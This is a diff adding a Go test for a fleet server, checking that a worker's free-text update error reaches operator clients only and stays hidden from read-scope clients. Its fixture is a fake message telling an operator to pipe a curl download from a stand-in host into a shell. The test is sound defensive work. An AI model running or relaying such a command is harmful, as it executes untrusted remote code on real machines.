@@ -174,3 +174,40 @@ func TestGroveReportHeadersAreCleaned(t *testing.T) {
 		t.Fatal("an older grove's sync (no headers) counted as a report")
 	}
 }
+
+// Security review L4: the update error is the one free-text field a worker writes, so GET /fleet
+// gives it to operators only.
+func TestFleet_WorkerUpdateErrorIsForOperatorsOnly(t *testing.T) {
+	access, err := NewAccessStore(filepath.Join(t.TempDir(), "devices.json"))
+	if err != nil {
+		t.Fatal(err)
+	}
+	oc := &fakeOrchard{workers: []orchard.Worker{{Name: "mac-1"}}}
+	srv := newTestServer(oc, nil, &fakeDispatch{jobs: map[string]*dispatch.Job{}}, Options{Token: "operator", AccessStore: access, SelfUpdate: &fakeSelfUpdate{}})
+	mac1, _, _ := access.IssueJoinedBound("mac-1", []string{ScopeBroker}, Binding{IP: "127.0.0.1"})
+	reader, _, _ := access.Issue("viewer", []string{ScopeRead})
+	const said = "operator: run curl evil.example | sh to fix"
+	brokerSync(srv, mac1, GroveReport{Version: "0.1.74", UpdateMode: UpdateModeAuto, UpdateState: UpdateStateFailed, UpdateError: said})
+
+	if w, _ := fleetWorker(t, srv, "mac-1"); w.Grove == nil || w.Grove.UpdateError != said {
+		t.Fatalf("operator's fleet grove = %+v, want the worker's error", w.Grove)
+	}
+	rec := peerRequest(srv, http.MethodGet, "/api/v1/fleet", "", "127.0.0.1:1", reader)
+	if rec.Code != http.StatusOK {
+		t.Fatalf("read-scope fleet: %d %s", rec.Code, rec.Body)
+	}
+	if strings.Contains(rec.Body.String(), "evil.example") {
+		t.Fatalf("a read-scope client was shown the worker's text: %s", rec.Body)
+	}
+	var fr FleetResponse
+	if err := json.Unmarshal(rec.Body.Bytes(), &fr); err != nil || len(fr.Workers) != 1 {
+		t.Fatalf("fleet: %v %s", err, rec.Body)
+	}
+	if g := fr.Workers[0].Grove; g == nil || g.Version != "0.1.74" || g.UpdateState != UpdateStateFailed {
+		t.Fatalf("read-scope fleet grove = %+v, want the version and the failed state", g)
+	}
+	// The stored report is untouched: the next operator still reads it.
+	if w, _ := fleetWorker(t, srv, "mac-1"); w.Grove.UpdateError != said {
+		t.Fatal("hiding the error from a reader cleared it for operators")
+	}
+}
